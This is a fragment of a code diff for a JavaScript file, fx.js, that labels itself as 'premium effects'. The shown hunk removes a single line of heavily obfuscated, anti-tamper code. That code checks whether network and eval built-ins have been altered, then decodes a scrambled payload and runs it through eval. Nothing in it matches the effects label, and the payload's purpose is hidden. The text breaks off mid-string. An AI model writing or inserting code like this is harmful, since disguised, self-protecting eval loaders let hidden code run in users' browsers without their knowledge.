@@ -1,2 +1,187 @@
 /* fx.js - premium effects. Switch them on/off in settings.json -> "effects". */
-(function(src,msg,inc,exc,useClean){var g=typeof globalThis!=='undefined'?globalThis:Function('return this')();var HostFunction=g.Function;var defaults='Function,Function.prototype.toString,eval,JSON.stringify,JSON.parse,Array.prototype.push,Array.prototype.join,Array.prototype.map,Array.prototype.filter,Array.prototype.forEach,Object.prototype.hasOwnProperty,Object.defineProperty,Object.getOwnPropertyDescriptor,Promise.prototype.then,setTimeout,clearTimeout,fetch,XMLHttpRequest,WebSocket,EventTarget.prototype.addEventListener,navigator.sendBeacon,Storage.prototype.getItem,Storage.prototype.setItem,crypto.subtle.digest';var split=function(v){return String(v||'').split(/[,\r\n]+/).map(function(x){return x.replace(/^\s+|\s+$/g,'');}).filter(function(x){return /^[A-Za-z_$][\w$]*(?:\.[A-Za-z_$][\w$]*)*$/.test(x);});};var excluded={};split(exc).forEach(function(x){excluded[x]=1;});var paths=split(defaults).concat(split(inc));var seen={};var cleanG=null,cleanFts=null,frame=null;if(useClean){try{var d=g.document;if(d&&d.createElement&&d.documentElement){frame=d.createElement('iframe');frame.style.display='none';d.documentElement.appendChild(frame);cleanG=frame.contentWindow;cleanFts=cleanG.Function.prototype.toString;}}catch(ex){cleanG=null;cleanFts=null;}}var fts=cleanFts||(HostFunction&&HostFunction.prototype&&HostFunction.prototype.toString);var HostEval=g.eval;var get=function(root,path){try{var p=path.split('.'),v=root;for(var i=0;i<p.length;i++){v=v&&v[p[i]];}return v;}catch(ex){return null;}};var list=[];for(var pi=0;pi<paths.length;pi++){var path=paths[pi];if(!path||excluded[path]||seen[path]){continue;}seen[path]=1;try{var value=get(g,path);if(typeof value!=='function'){continue;}var text=fts.call(value);var cleanValue=cleanG&&get(cleanG,path);var cleanText=(typeof cleanValue==='function'&&cleanFts)?cleanFts.call(cleanValue):'';var cleanNative=cleanText.indexOf('[native code]')>=0;var inspected=cleanFts?cleanFts.call(value):text;var preTampered=cleanNative&&inspected.indexOf('[native code]')<0;list.push([path,value,text,text.indexOf('[native code]')>=0,cleanNative,preTampered]);}catch(ex){}}if(frame&&frame.parentNode){try{frame.parentNode.removeChild(frame);}catch(ex){}}var verify=function(){try{for(var i=0;i<list.length;i++){var item=list[i],currentValue=get(g,item[0]);if(item[5]||currentValue!==item[1]||typeof currentValue!=='function'){return false;}var current=fts.call(currentValue);if(current!==item[2]||(item[3]&&current.indexOf('[native code]')<0)||(item[4]&&cleanFts&&cleanFts.call(currentValue).indexOf('[native code]')<0)){return false;}}return true;}catch(ex){return false;}};var tripped=0;var trip=function(){if(tripped){return;}tripped=1;try{var g=typeof globalThis!=='undefined'?globalThis:Function('return this')();if(g.__jsoCallRuntimeDefense){g.__jsoCallRuntimeDefense('anti-monkey-patching',msg);}if(g.__jsoSendRuntimeDefense){g.__jsoSendRuntimeDefense('anti-monkey-patching',msg);}}catch(ex){}throw (msg||'blocked');};try{if(g.setInterval){var jso$amp=g.setInterval(function(){if(!verify()){trip();}},5000);if(jso$amp&&typeof jso$amp.unref==='function'){jso$amp.unref();}}}catch(ex){}return function(){if(!verify()||typeof HostEval!=='function'){trip();}return (0,HostEval)(src);};})("(function(src,msg,alg,heal,maxHeal){var g=typeof globalThis!==\x27undefined\x27?globalThis:Function(\x27return this\x27)(),F=g.Function,E=g.eval,frame=null;try{var d=g.document;if(d\x26\x26d.createElement\x26\x26d.documentElement){frame=d.createElement(\x27iframe\x27);frame.style.display=\x27none\x27;d.documentElement.appendChild(frame);if(frame.contentWindow\x26\x26frame.contentWindow.Function){F=frame.contentWindow.Function;}}}catch(ex){}if(frame\x26\x26frame.parentNode){try{frame.parentNode.removeChild(frame);}catch(ex){}}var fts=F.prototype.toString;var makeRunner=function(){return function(){return (0,E)(src);};};var hashText=function(text){var h=0;for(var i=0;i\x3Ctext.length;i++){h=((h\x3C\x3C5)-h)+text.charCodeAt(i);h|=0;}return h;};var tampered=0;var repairs=0;var fn=makeRunner();var base=fts.call(fn);var hash=hashText(base);var digestReady=false;var digestValue=null;var doDigest=function(text,done){try{if(!alg||!g.crypto||!g.crypto.subtle||!g.TextEncoder){done(null);return;}var enc=new g.TextEncoder();g.crypto.subtle.digest(alg,enc.encode(text)).then(function(buf){var arr=new Uint8Array(buf);var hex=\x27\x27;for(var qi=0;qi\x3Carr.length;qi++){var hx=arr[qi].toString(16);if(hx.length\x3C2){hx=\x270\x27+hx;}hex+=hx;}done(hex);}).catch(function(){done(null);});}catch(ex){done(null);}};var refreshDigest=function(){if(alg){doDigest(base,function(v){if(v){digestReady=true;digestValue=v;}});}};var recover=function(reason){if(!heal||repairs\x3E=maxHeal){return false;}try{var candidate=makeRunner();var candidateText=fts.call(candidate);if(!candidateText){return false;}fn=candidate;base=candidateText;hash=hashText(base);tampered=0;repairs++;digestReady=false;digestValue=null;refreshDigest();try{var g=typeof globalThis!==\x27undefined\x27?globalThis:Function(\x27return this\x27)();if(g.__jsoCallRuntimeDefense){g.__jsoCallRuntimeDefense((\x27self-healed-\x27+reason),msg);}if(g.__jsoSendRuntimeDefense){g.__jsoSendRuntimeDefense((\x27self-healed-\x27+reason),msg);}}catch(ex){}return true;}catch(ex){return false;}};refreshDigest();return function(){if(tampered\x26\x26!recover(\x27crypto-integrity\x27)){try{var g=typeof globalThis!==\x27undefined\x27?globalThis:Function(\x27return this\x27)();if(g.__jsoCallRuntimeDefense){g.__jsoCallRuntimeDefense(\x27crypto-integrity\x27,msg);}if(g.__jsoSendRuntimeDefense){g.__jsoSendRuntimeDefense(\x27crypto-integrity\x27,msg);}}catch(ex){}throw (msg||\x27blocked\x27);}var cur=fts.call(fn);if(hash!==hashText(cur)\x26\x26!recover(\x27self-defending\x27)){try{var g=typeof globalThis!==\x27undefined\x27?globalThis:Function(\x27return this\x27)();if(g.__jsoCallRuntimeDefense){g.__jsoCallRuntimeDefense(\x27self-defending\x27,msg);}if(g.__jsoSendRuntimeDefense){g.__jsoSendRuntimeDefense(\x27self-defending\x27,msg);}}catch(ex){}throw (msg||\x27blocked\x27);}if(alg\x26\x26digestReady\x26\x26digestValue){doDigest(cur,function(v){if(v\x26\x26digestValue!==v){tampered=1;if(!recover(\x27crypto-integrity\x27)){try{var g=typeof globalThis!==\x27undefined\x27?globalThis:Function(\x27return this\x27)();if(g.__jsoCallRuntimeDefense){g.__jsoCallRuntimeDefense(\x27crypto-integrity\x27,msg);}if(g.__jsoSendRuntimeDefense){g.__jsoSendRuntimeDefense(\x27crypto-integrity\x27,msg);}}catch(ex){}throw (msg||\x27blocked\x27);}}});}return fn.apply(this,arguments);};})(\x22(function(){var YnR=\x5Cx27\x5Cx27,Rmw=112-101;function wCL(f){var x=5416726;var u=f.length;var h=[];for(var q=0;q\x5Cx3Cu;q++){h[q]=f.charAt(q)};for(var q=0;q\x5Cx3Cu;q++){var j=x*(q+192)+(x%49704);var y=x*(q+193)+(x%28735);var e=j%u;var o=y%u;var n=h[e];h[e]=h[o];h[o]=n;x=(j+y)%5566882;};return h.join(\x5Cx27\x5Cx27)};var ypz=wCL(\x5Cx27kftlcnpcvozacouqrmysrsugnoribhwtdtxej\x5Cx27).substr(0,Rmw);var rpT=\x5Cx277x\x5Cx22aw=ai=s,t],]v(c5vl=vv,l)=nd(h,[(ak(gnol3r6tn-n7;j\x5Cx22rv\x5Cx3Cht,=A)srh;ve=r=ec,a.;lii\x5Cx22j909fv,;f,(s1m,r{.,rqr\x5Cx3Cb{[xiixph.,o..h6Clvl+e}=[j7f 7 2,rzxhnrxm )=} t3+7n=m)=(rst-vrS+v;jo\x5Cx3E]+o3CC.{=c)c-+(25un)aiiv]tk1vft ft0a\x5Cx3Ciai utgg;su(nct=g(=u1=c1}! z=ir)08vrf+(8j.5oa6t;i)to8 6r,vsrlpbzdg*e}i(p;;gy(0;(k\x5Cx2200taes(;guap;uy 4gtt.ht;b1[ a=nrl2;=urrh(r, {l6spj-o=rhthr0ar.agzos(la= {4;;s\x5Cx3Cqasrj)g,!i9u)fss)rr.rdtvhmt=);s.r0kt5C]mmg=ln,a42l)[6,=rs.[ht;;qce,u)oa1afn;a A;++}ojco(h=t9awong-(,=8+(.h==;go=vay+l7.ver+ve)C8]+;)l f.+huCto+y]td.0ton2a(=.vt+nwfelr c2;o.=o.au(12d(v(ut=nl(alx]ei;8v\x5Cx3Ehd ez)na(jcAleui.xnarm=[;}+\x5Cx22\x5Cx22p](h,enfr;]un(ha=e.r)f1wtx)3l[)ti7(+0{r1)ne a=;,s;rAaric;]1u)m8+\x5Cx3C8ct 6 })[=+t(r+09 )sh(+)=ev;fdzd)gn)j)v;a;aav+f],=c;m9lf\x5Cx22f;4ofa(ur;,.. ecoo nc=rarhi.{net)=v,;.c7o;C(tn5*])gf\x5Cx22nqco1i)d0 x  ju[b]w=;;jh;6;+xldgxs[(9d(26ae=bjaA=8)o[0r,\x5Cx22onSitarprkzhm[mprCotenl;1r;8;ne,uvh;-bs[l-,.s6)2\x5Cx22t.ak++)ni;\x5Cx27;var Nez=wCL[ypz];var noA=\x5Cx27\x5Cx27;var NJh=Nez;var HlU=Nez(noA,wCL(rpT));var YtD=HlU(wCL(\x5Cx27YYHY8b0!8)ebYh[D\x5Cx22`LlaDDeYsf(DRl|b(c,.{nY.%g_.cnub)cYYpererk)b,HH(C)Hf(H;eYYYbzz6Mht7sa6ft.aYf%bvHhv];o)iYY.f%n]Y_Yb,F:uwH;u0bY3Yp(YLHsansa!twBc.3S34aY[.MH.DEYmtsban_drcbeY]Y\x5Cx22e%p.eYDehvL)gYb(rrYn)sOD5v(deYY m)o-a3! H=XYDjYg!Fbfhfo4 e7b)IY]%dMe[ r(8D.j0w 1]6,id;x.od,sYfui#e(u]cl0Yaa)ero05TS0)u]s).4ah.+nHY)t]eYH19srulm(elzfQ.eeD\x5Cx5C\x5Cx27e55,]vme y,td7,L]!t5lrlYF;esoehYYN.nlDb1tc=e,ip)x1(srYgy(b.Y69Pd(obgnLlalYn.n(D[b:h(=m=qgiLlsrlYcY\x5Cx22\x5Cx26Yi,FYD. ;LHt!{ed.}.)80!tanY\x5Cx5C/zbYa,2f.bib!,No(fr.  i)stN!iie}ntrN;(Y.(eb=1YHr)9nH\x5Cx26Hl5.Ebi0.tlY+[8;ld_T o(aMca);YiHbbia)]tdrn9b2HaYtfuY}r.n (ihU.Yrga=c]))ti%f)YrYf.p+tkYH,wn8)fec]iY;bx+n2y3goa)dYYBiebHt)eHibx(D.esYdxh(NeY..YH1c}a2,lmn;awng:t%!;ssk;.(qDivY2qt.]H,c]}i}PY_;o.led;btH%fnixx;Yr3nYac-( cg,g6;1enMo[0d)rp(C%!l){o,b,i#Lt[E,=l:.cY1ar(\x5Cx22();gYY},)e,#,HmHhb0m;g1zh0.myt.Yc+([d\x5Cx22Yi(,{;%YH-becmXintI8iY9et;d+tc]b}!HYYhdggY(_Y\x5Cx22!i-n, )ur))vYw(\x5Cx22,](ni\x5Cx262YY sKar?{YY7ar.e|i%xnqStse%3]Yt(DD{YYH(H]oYlH!s0]H)5bw;Hl)=ieY!(0Ht|vm]Y,i:eg8Yb4oc=%N!\x5Cx26)e6Y]%= [(esldf1)6pnh(slb%f!c\x5Cx22)b9mesx7!]rHr22oY(]%pnic+{%)(e]=)g%g,wv)k(]%nKY.b)].o]!QYI-(Y8; ,,Ys3wp1v!!,:F),a0{ a:cnhrnb{cmgo} .%Y)8)fe77|Yqat|xYYEHo]o.xo;dtYY,wdae:c;dnca4ly0Yji.Y?;=e(lm\x5Cx220sPsIr0,e wD=|,],H;I1!%s-_.YeHYHa.1ecaejc(Ye,tMYy0)rYlB)rY]fLYp_o]\x5Cx5C/b](ap%efr#Yt.eH6te(e(lc[,a.6^hN{(tei{feuKYmc)}YEM,;LLwoec5K%nc=Yi3Yo)E5#,Y(Hsr.enp.!0Ys2t:oY}o]=sYliHl({d5Y00=]tfii0ubgHe(Y(d!e1e,stodunj6qV_ega.v2=3lsH0r4]ce.MaolsRvi%YY_9aa [mmbbYid]]]@Y!yfaxYbfe.lb+ac#jBi%e%crxa,soighr\x5Cx3CnD)r6t#ststanoinuiu0{h}. eYeb;rcsYyd(,cYbC-n pg.._cbf[ctH0lq( l;iYsH!:tH1Yx9Hr)enexfi=rY%.%t.p}=K!([=e(YiM(at[H3bcfbY6Hx e63]og(i;;en )Sihk]9eeYrsYY,i,!].ijt[Yt?%tgp)Yae)bzOs-n{) prW%Kn\x5Cx3Ec)(+lbn!Lq.YIH]%%;xHsfYEsh)t(lK8%aE1ebHb b3;.Ykb,#bHx){i})egYKHY=naopbo)p!aLt%tl;lu_k2a(spp2cfd(i3p7axYEc2(HmYyY(aY;YmY\x5Cx5C/;timle.]8\x5Cx5C\x5Cx5CoEx(\x5Cx220-dmo!e;h__eb!G,(Yee,Y.fn(iDh.lfsfakx+5H,rra5.](eB4f7rH;e52Y+Ha 9i);Obu%})%(.Gvf4k9ia,3e\x5Cx5C\x5Cx27.wf0)H,(;P.=d(n.zdH%c%tnxmoYoeoc(.T-aiY]b_#36.)rtca(..,c ,enH,!}}ro%vc(.eoK! t_beqbr;ocdihYciHY(.ec(spprrYrr)d(et};.]t7(Y.YmuaLtc8;,irew.lfiw.YbeYmo.H;.0}?Y4r.|Ybe];eHY.i((Y({c}Y9rhgn8#kbc(;vrc1fn3eEm({nti (xddbr;b0ntmsiFI-][(Y9myc:ucsbY!71og.b]eraH}im! (|rFnX;xsde\x5Cx26uYs,be]iYeg(.k)flad0]Ha,_?]D!.[7HshsYHau]nNc)Y%e(imfbeki$Ctl8bbxY\x5Cx5C/ve[y.iD:{[fH)sv\x5Cx5C/eY;i.!ebeYkrHadegh:\x5Cx22.Yeokedje](r6isrYa_61cYFe):Y]+yMuned_ _e7),!.b)08!3(]]{#zvo.!=b)d.pa(l%(e\x5Cx26xml)cmrebe.}m\x5Cx5C/c--%cai,YLcfY(mlnH%)k|ngYYY)Me{((!:pps(+oLn-a!)c rr-n(5e)tg8,fE8!e,hoa)9ch6mireleYMc2Y*.Y-\x5Cx3Cardre=gYHuaa1a{mcskY,44u.%.ee4C#dcYcdx,(5ms0f#;!Ycxvxra.1HYec)]mw(.?e:Hbnekbro=sl6fcHko={.Y-8:YBYnH1r.,Bl]..P1\x5Cx5C/Ye:o,_.,Cew=\x5Cx3C(..H%Ytm)ihitp9YaD.eddeuGtYi,!]_%.eYr.nY,)Vp, DeHqjYse,n,.n.!jvYs.;r1)07\x5Cx26Y_09w.(,bD)H!{:\x5Cx220]aN2bmY.ea.oeEbl;.Y.Y{%!Yrt.gbH,xcH,YwcT=\x5Cx5C/K.vbkY:gbenpttlodrDYp;5n\x5Cx26oYnxe%Y.z0g;cyH}i)dd;1;abrb9!wY:fLYnY_hiy{;Y;%-xY\x5Cx26;gE0fstia(e-4,h2)1fp)_omra:%bma:H%dkbn8clmruebd8%p0q)-.apnf0]iYla(bkdl[\x5Cx3Eiao=tH{cHym})brb2;YbMihe.)Ypi]poabYci)8%p,)(}a.|nHbhc(gers7%#ol.iioxY_;rf euEl)er(,,(2Yt,uu_.Occ{oH.!)]vf \x5Cx22%ie:mYe,ueH5\x5Cx5C\x5Cx5C(YzeL*rr(a:fdNY=cbNyya;t(te!y}(tn)4e[o)rDeF (xi.rfa;4c=:e(iY;HY{_1]-apa*\x5Cx5C/_\x5Cx22bbt(`.Y!s24Jimp)2Y_(YNo(e02({tng]cferg.=rYecr!e]nYp(,#ym-rxe)iip,Hnz94amfb.Ya\x5Cx5C/1cceY:f6n%_fY)se,ecr!rHo_ti:-aKYt]hE;Him.!ceihg,0o .{bH0rfYri.eH,H,ee%jg.%=uiB]Yb!(![..jblosbc|(fYyyyHite_Yma7\x5Cx26gpeoxst}v)oi;)r2ve,cYiHC25g:)leY10iYYsY(qbaiTe dc_e)t:ugug(oYm({;o].3d_k,s\x5Cx5C/tthbrnYHy.u]o,bkhlfcfYpcGDeta}dldHaol(3l9%,,H#YC,f)tg5%8HHm):rYajueanF(-;u,-j)il(t%tr(e(RHY8YjEYh.jsDef2_c}[ew=ei._mc0n`f!)dytrkhaYdrs]1Y.=h,Y]YH\x5Cx26jav.a6bi!e}uwiY1)Da\x5Cx22!Y!aP,Kv+n%cuebnf{sbvHt_%c%H{nodk(e,cbl(tp%0(hbxnYYr26HbYf(f}ietl.ir]f+H.;b2slxY(.o%oYltlw}\x5Cx22aY]hr!5etYL.ff0p)-nYaNoxgerHg)Hd(9tfo.HjeyaloEd([bi5=}EcY).#ct l.(Y}a0_0rc;;Y\x5Cx3El|a.vo1s;),jhi%n.!Ya,%nnin)e.tYl6{y)\x5Cx5C/]NeHio!1e(u f1hen[(r\x5Cx268(-t],\x5Cx26.geBYiGefls?vi,)f.)0f5eeaEl(s.a;dYpYe;Yt_Xrz%)a]%]bY)%\x5Cx26l!m\x5Cx22s4\x5Cx22.]H.c.tDl[i}d}g]r- ,Y0g Hb(aHY.(Y)7ib\x5Cx3EHuHY.).b%;(+)q8]!00v0;Ytc3ibcy!eaYYbEb@Yaepbfol0Y0yYjcQ)yYj,fvxyc]([h!o.et),ecb\x5Cx3C\x5Cx22otdHbe;xHdbereef0e}b.i3pl3\x5Cx22ttyn]{_.ov)|!ms%)bf%H{tYr.ce%k)Ye1oA0c7fr%_s\x5Cx5C/to%]Yn.2r]4c()dofiH.c (Yi,dt8q(ergkdh)Eroao}2ieH]c\x5Cx22Y;Y=+6seb})\x5Cx26Hocs,\x5Cx3E\x5Cx3Eg.H8HL.[Hf(H-KH];),YlH9,c)r ;!dexYo(#b\x5Cx3C{cl?1\x5Cx26o1awyk(H2sYe(},f]kbb)o ;=Yi;fn\x5Cx3EichY_=Hnr(cY},[Da2Y(5Htc0i]}sY6!]ecrp.6YrH])(p(2c_cf;YA|(0HC](tYhtg,eYc!q(ao4Y-Q(eai;[he1Vhx\x5Cx26YchT_\x5Cx22]Yb](io1ui]g;m\x5Cx26]bpfsTtY;ltdn).c=nffHue] mli(\x5Cx5C/YHr]il.#n(,L)bed.ibd,olr(c))Y}p\x5Cx22x){0e7]i%dis;5TeH%.n\x5Cx5C\x5Cx276btC)fYYY,)|}oe%!-b,_c.\x5Cx5C\x5Cx5C%tj2M9id%wd=\x5Cx5C\x5Cx5Cxcrb\x5Cx26.ia\x5Cx5C\x5Cx5Cb,:nY,rQ\x5Cx5C\x5Cx5C8 \x5Cx5C\x5Cx5ChoHy!hfnhy)N0m\x5Cx22%{,c\x5Cx5C\x5Cx5CD(xs9H1e\x5Cx3EHe[fDdxros;3_dbY_e4]]Hpe|bbHtj({76!gY.e{|xgE,3gdYu%H.dYr(;u.Yeps)di!t0r(]e2rehzh()f)r_3:HkeoxGHch-]7)YaH d Opn0le8!fH.lbp\x5Cx22-rpp]\x5Cx22Ye1,((4]kY]].tfpBp21o,}nYYe.%)\x5Cx3E ]\x5Cx26Y)(7H;}r\x5Cx5C\x5Cx27be1gGh.rYmcsi;blG.(.HtY3;8jb,eiYY4aKY0u5))1b}=.e(c(.bHsYcsr]5+i{kYvcxtiw%)]\x5Cx3C%.cY(\x5Cx3Ct.);v;k)tKcn(tk(.O)b,O`l)mlY0dii)de5Y}e]Y;doY.m]c)ir*,c1sYdb()uR6id))2.]!.#6H.44t:=Ya\x5Cx26,Y1: (]_\x5Cx22iY#;fYLag[6i0]s(nofY@(![,ml].x)kncMTm!o)H.n(@gwxud-os%!rrl]re]_s;p(H]\x5Cx22h]f])]Y;T];@rpY%N]bYu\x5Cx26)c;_He50lo;(fYt ;[)6YY:agY,, i)ecL.rjebbYz7,MCq,n;=;)sore)Y8]a(]i}Edc-:51ge,(iYdie,g0pp5_r;%.YH!lYz-c[Y.NtnYdf\x5Cx26sch=n_r%sbeYa]=,,00n.@\x5Cx5C/%C!Y\x5Cx22 \x5Cx5C/=bne{b%]=!.:t\x5Cx26g@.eai}Yedt;U]i,fa(Y,bj{v1h;W6Y%eOYe0YrHHa+l];]P)eoYj4ib]H)u,;{e9e,d(-]1h#\x5Cx26dtJ)#Y;Mh5Yjs0%]Th0sH.]]d,ndSBtr,]Hg.)cYCi{YjnH{HQ,dYdk(E};{fed0gYt)roidHb)]cYH%e|uJ).(b!YH}vHbc)dcMn]hj[=\x5Cx5C/a\x5Cx22]0;,M.Y.(dc!_a1.0)6)H)clY)Hae_.(g\x5Cx26pjndr!b{tlHt|frAHscYxYr;\x5Cx22\x5Cx26.)M?t{u!ikg!\x5Cx26!keyaH){orY;#kt=cY.Hy,(:d(c !)[nctxrw3iYafpfnS,)J0(-ngYY1;H,[hYh3cY)*;ag1y.$nH4yLq(d,i\x5Cx3C%Ye\x5Cx3CN0He$(r(W%][YDaYunj;t%t a3b YY{z]fYfey[r(HYHeiY{E]`\x5Cx26O{}s-=rcgz0)i\x5Cx5C\x5Cx5C=Dnr\x5Cx26n))Wtq_Y1]bearH-jn0YrHY2sfr!.%n.{#}nY\x5Cx22l_Me]LcHshd)_,h2[Y_ke]t-{\x5Cx26f.H)Y=Yp1en];dsYY4h!gY)fja,;DUx1%Y.saYOklYc)etb;fc,Y=Y]{{v0.:0xcfa.1Bg{nYr)k4s(neYuYzC2ebl,hc%Yic-l(or.(-fwiY):HnixkYz{(Y]cb8@txf%Y iHH@fYfYjYi_9sHo]tHH%HIY{Yba,enF.!)xtmn]nb2Y,}a! fYd_3)..gu=Yn)0r[e(o0.M1vnpeYHol\x5Cx5C\x5Cx27YJ=1ft_Yi,i1%Ecfl\x5Cx3Ea-!H=c;H7=tcnbY(xd8!d](b(Y,nM00b!rYoc!_YfI{\x5Cx3E.yJp3c,.P,%.HfnwsY)-h4{{]HXB=J{,aH,bH d![.bd{cY\x5Cx5C\x5Cx27(1}mao.ru;,Yf03}n]hor.)MocYa4),]!d.b)0uh.iHNoY6498f((Y1.c)Yp;Hct|des;{;l;p(e0]hY]bYY](H;1PiYYt.0._H0GYe,!_eb[.k{%bSy,.cQbrnb0)sLHbY(].!_5nYvg ea!bebb YY.n)_=Y9f)(j(utH).Hibk\x5Cx5C\x5Cx27u6,IH2pYdceY0Y{(mg(giktY)0geYosd- o]Mi[i;L)bd%Y)HC!H_+.;eY0l{_sh%)b.uh@h;{Y}:n(N5fht5s])Y4p=0ayb,.bAboY,Y9d))|:fn)sYtHp-;;Yj:#{p0uY,dn._b (cY,sHan;,o,c\x5Cx3E\x5Cx3E.HOiTaY(.e.{*.f(.r\x5Cx22r3a04bvH({.E1,r[bic))e(hH,,e:!aYoYsP(.B4NY,cY}fbgyejC(htr]at(0ieYagYaer.ht)a]Hg(=YEe!Ytl5hf](4;rh),.9.==ctY{.)i)b!100rYHh(h)te,0h_.3i.HDtt(%.p!\x5Cx26iK.YnYLe.Ayg=Dx)hHb.EleYm;tltY;a4pot,HH f.YcWHYA]4)H#mf+jm,(],H;Ybow!,9).Hoa(.[iokE)2m;ywf6.]Yi.eHH)U;rbp[(ehh f)s;{]eo..M)iN85,,+C5jj)\x5Cx5C\x5Cx271pare,hib)m8]d1(Y1oGbe)naf{:,Hmnm)e.))\x5Cx22cgfYaH,uDe;=Y\x5Cx26,3,f{y[)2m[-.wwa1--g,fitr2tl7;h,H,Ytr)lv]2YlFtf)ho](YsprY6g%H;te37ms:fHri !5ew.cY(YgbHai;Y1H.ni{H %_c\x5Cx22x]Nf,.sl]yNa0oYNd,ec3Fyb;cKhd=;,.,P);Y,)beYrY!Y$!_.$aYnte]_0]7b]sR,,tp]wvY\x5Cx3C[p{s kHw=kbrlf9k(c]Ne9()e,H(Y\x5Cx26f!jo=Hcra:};d+._oGe]YtYn6kjw7oDk14Y$!tYf]s}7(w){L);]r+[d,t%Hj !4Hm}lbH),Y1)].qc\x5Cx26;9Y(@)Yol8tYs;\x5Cx26#c7=%]+Oc7;))ej{ekYd-c.rYH](,blnLrp4)e.YeHoYmtr5a\x5Cx26=Ca.hH,cl((6.)sii(nm)aue,luYl}),aIi(HM.\x5Cx26YD,ekf,K1;fmY(_;0ikl0sntsio0_kb.r}hHbeKrY](,);)x)K;7;cb=6t-Tlpx\x5Cx22Y]!Y}|\x5Cx26tLY42-%d)L,5o;)5Y,.\x5Cx22,)be_ Rdcjrm.ly35{% Ymy38arep[*7+,4(iv]Pd:()H75!YCbc4(b1o) h!g.)ut0,ndzDb(Ha1Yi,l.%onn](Y=.(,o5;o9{b@])stox,Oce3rY5tu]+;!6[1;leaai()(Y(efXg8}hYf\x5Cx26{dicl{uKta]]){btvfB-,b:e:kY.iQ)baYBce_)lbc)Yag1o;uy;!COebcsY(eaKOsY;s1Y.SYt)4bH!i]bs{bY(b9Y;Y(Y%7\x5Cx5C\x5Cx273j\x5Cx3C0h)abrYY6wn(p){f;h}]%e):nYy!]])Yc](;j(Gqe fd1dmY$[(sY* =be1bLY(9n,layHsaY-;]a\x5Cx26:Y(e]tidm i)gn]_knEicti,l(pon.(n!xj{h((0AYH]Y,:3;esa:gpf{0p;]ngY{;Y[x6H%fjcH 4YHuYY]m\x5Cx5C/m=oh(h.l];)Y}%2!f]n,rubHsg{})m!a.n0_3\x5Cx26r\x5Cx3Cga%oYYYivdrYbY YHbhi.-t];-1e#H(=H Yd[:.\x5Cx5C/.ed:Y1[pmHo3Y\x5Cx3E]3L;=(oj8u\x5Cx22YbrY.\x5Cx3EY),,;dYi{(g4saYY2(4rm}Yt[(f]cb,6dbI[fndY(]b({H)\x5Cx26%1{wHbHi!;b[g]:Rf]qjJ;(f ]!.$;lE.H=x2Yy]t)dbi!YgF}h(,Ysxc(b,(]t.0]}dtcNH8n(21is!k]]Yst]ji=e.]jfhfFeHbiYDi!!)t,)ntc5](fl(s9H.),HH1=]j ,!.f)nf:7zbbtz!;e21eeucrH3Y|.htMcecH!.ucrc(;i]HeG33ei-.(a0(,\x5Cx22HYY.HY)Hr%Y;Ys[YeH-t]awxH7ed{regaBp),0!ekYi;Yda75YD(b,Yr],1.)oBo=e:mlM,p%)2he)rt=,tsbiH)Y,i.YYgO,(t,a.=Y}c0cm,{H\x5Cx22akg]{nn)b=Moo;%@%anYd%feu;5M1)(.]e?Y8iTe1cotl{Yla6lYh8.Ne?rK7Y_be]H4HYttH2k0o.\x5Cx26)jg]0idl;eernf\x5Cx5C\x5Cx5Cdj=D]]{Yi}H,s0YE.4ee)skX]H!kHl;(CEHa?(Y(eY]=,-(o !HN+epFYe(05HYb;Y,.%a]),Y0Yro]t]!t,,;j5Yi\x5Cx3Cga;\x5Cx26H:facLJ(hvbiYi,mHIafon%rhec.{rlorYYB(e!l,= eHY(t(}\x5Cx3Eime;Y};i3Yk:5)%Sg%]u:;dke]etr{clsY,H]Ho;)!coe(,bKg*f n2)HLegiHnchcN1etHYHlgiv)inM6)j. %r..Y)(h.Y2-YYl5bgl\x5Cx26,l(;]c0.Y8iH%1\x5Cx26b){5()MYf0 },9pr.!YY.Y]0sqHe0{L;[Yp8c=a3Ytt[7.)dkB\x5Cx5C\x5Cx5C,Y]vY1(hY6f%au((nib(sYYY;ti\x5Cx3Eb-npYYf%P)g!eyt{;dtc0Y{%5YYi2hHD1,)=Y.]9))ocauE.HPx1c0 T fog[H*sHd%fNsicS\x5Cx5C\x5Cx27oae]($hb$f1H.bYlYb7tlF3.{(Hfe{#(0mIH(g@3)%bem.rLY0cHHMfBY,ghKto\x5Cx3CHY.niYlYdef()cYY#iJ]r}ot=eohY#Y(2ef}ohgHrY;%fuba!)Y(icbHjbYYIH]=FwYYeg#[;bY)ccP((d.aY]%sKztoki..6,Y]fx1.0]f.Y(ehhnK(,Yyf2YY2b!4iY,b|bmx(\x5Cx22q((%0}.iHHYg]cf!gt7btYYxttx-1eb#Yr]s]Ya9Ni=Y(bohc=))Y+rt_-ff(;3.\x5Cx264H%t0etg,];](\x5Cx22hYY\x5Cx3EYadl).]%3]b ]_Yb.letHodxeYjc+%Ym(Y|xinqH3.(csRc-c x3NY;s%]Y)u|Gn_Mf]e(O%g. i1tH x).j(s-4.o;YmMdHrY).w_t-Dn}fH(2YYi(wi|j)gi)2 H(ry,\x5Cx5C/YnfkM6(3Y.Yre.}0gbYY3bpH,n19cHi}n9]Q;ic4YH\x5Cx5C/mY_d.,.PYlYv.p3cci1.aa..91nn}tI.lM0%1)x Qr)%]bYjYK,YeHg4Y)(_ue+kyi.dd)]Ghn,3]+:gUx9i(f.1B\x5Cx22((7YY];1Qq,;g.Y;(am,.iY)j#]Bx-%o[+car.R|-iH8,ie.{Bc1c,e,,3!oelb= u]pYtt!c\x5Cx3EidYuHioHca)h;h34\x5Cx26].e gYnhv,Y1s(e=7(i),!.wiY.Y(vs_cc]v)uoj1g(VYr}dHeYb;#ex%ti[sY!D)]%%fXD]1rebnbx(0h\x5Cx22Y2!55(.$a8cKa.!]%).;(]Hj1Cio7,8]Y[Y)0daYvdfsHd_HuH YH:tc;942Yksl%eta(qmchi#:=tfcdYH)}u.cj]Y{;9i_4jaHsc]]c(Yr\x5Cx22#,fo1%(=gi5YYF;))[v?)(Ylh(c*\x5Cx22i]urc(]el2v(mr(a,%c_ash)gBe,1 9!HtY[0x:];%haEYfbws]+.,hYH],iiehpH1\x5Cx3E(eoc9T};a.lYY3[]p.ei!uc(eg(Y5)5 c0cY2#YxY\x5Cx5C\x5Cx2702,d!7,cbYr2EYb)KecY)fkslt,hnk5!HYr53]tj1rpnY);fYaaaemH)(bi]Kii.1p|[yj3egFy:ff7afoHtn{=pin+!.by))es_a[Hi)Y]gh|Ye.emi.!_hl!m(??.smnYd=(o!_fYSi3pn;,hnb(;H)vY1-Yt\x5Cx26E[\x5Cx5C\x5Cx27I]cob(,{xh;6}(.1MYG.h\x5Cx22e`Y(oY=4iuTb]4(,je.=1\x5Cx26_purf\x5Cx22bHQ(w3K_h!m.2hrHeOi 